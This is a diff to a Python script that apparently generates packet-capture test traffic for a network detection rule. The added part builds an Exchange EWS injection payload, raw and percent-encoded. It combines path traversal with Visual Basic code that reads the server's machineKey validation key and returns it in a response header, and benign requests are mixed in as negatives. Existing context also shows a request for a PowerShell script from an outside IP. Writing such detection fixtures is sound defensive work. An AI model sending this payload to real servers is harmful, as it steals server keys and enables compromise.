@@ -178,7 +178,7 @@ def exchange_stream(client, server, sport, exchanges, dport=80, delay=0.01, pipe
 
 
 def reply(status, body=b'', headers=()):
-    reason = {200: 'OK', 302: 'Found', 404: 'Not Found', 500: 'Internal Server Error'}[status]
+    reason = {200: 'OK', 302: 'Found', 401: 'Unauthorized', 404: 'Not Found', 500: 'Internal Server Error'}[status]
     lines = ['HTTP/1.1 %d %s' % (status, reason)] + list(headers) + ['Content-Length: %d' % len(body)]
     return '\r\n'.join(lines).encode() + b'\r\n\r\n' + body
 
@@ -375,5 +375,30 @@ exchange_stream('198.51.100.52', '203.0.113.52', 41404,
                 [(b'GET /Swagger/Display/ver2/ HTTP/1.1\r\nHost: 203.0.113.52\r\nUser-Agent: Mozilla/5.0\r\n\r\n', reply(200, b'ok'))])
 exchange_stream('198.51.100.53', '45.86.68.64', 41405,
                 [(b'GET /1.ps1 HTTP/1.1\r\nHost: 45.86.68.64\r\n\r\n', reply(404, b'missing'))])
+
+# The injection placed under an Exchange application folder (field report, 2026-12-13): a probe, a
+# traversal to another application's page, the payload raw and percent-encoded, then ordinary requests
+# that must stay silent. IIS logs a space as +; on the wire it is %20. Dots followed by spaces reach the
+# page because Windows trims trailing dots and spaces.
+from urllib.parse import quote
+ews_payload = ('/EWS/X",1)' + LINE + LINE.join((
+    '#End+ExternalSource', '#If+Nq', '#Else',
+    'Dim+s=CType(System.Web.Configuration.WebConfigurationManager.GetSection("system.web/machineKey"),'
+    'System.Web.Configuration.MachineKeySection):Response.Headers("X-K")=s.ValidationKey',
+    'Response.Headers("ETag")="0000000000000000"', 'Response.End()', 'End+Sub', '#Const+Nq+=+True',
+    'Interface+Z1', '#End+If')) + LINE +
+    '#ExternalSource("BBBBBBBB/...+/...+/...+/...+/...+/Owa/popout.aspx/wssecurity/x509cert')
+mail = '198.51.100.34'
+for index, (uri, status) in enumerate((
+        ('/EWS/' + 'A' * 200 + '/...%20/...%20/...%20/nq-no-such-page.aspx/wssecurity/x509cert', 404),
+        ('/EWS/' + 'A' * 200 + '/...+/...+/...+/...+/...+/Owa/popout.aspx/wssecurity/x509cert', 500),
+        (ews_payload.replace('+', '%20'), 200),
+        (quote(ews_payload.replace('+', ' '), safe='/'), 200),
+        ('/EWS/Exchange.asmx', 401),
+        ('/owa/auth/logon.aspx', 200),
+        ('/api/items(1,1)/detail', 200),
+        ('/docs/and.../more.../readme.txt', 200))):
+    request = ('POST ' + uri + ' HTTP/1.1\r\nHost: mail.example.test\r\nContent-Length: 0\r\n\r\n').encode()
+    exchange_stream('192.0.2.%d' % (110 + index), mail, 41500 + index, [(request, reply(status, b''))])
 
 wrpcap(sys.argv[1], all_packets)
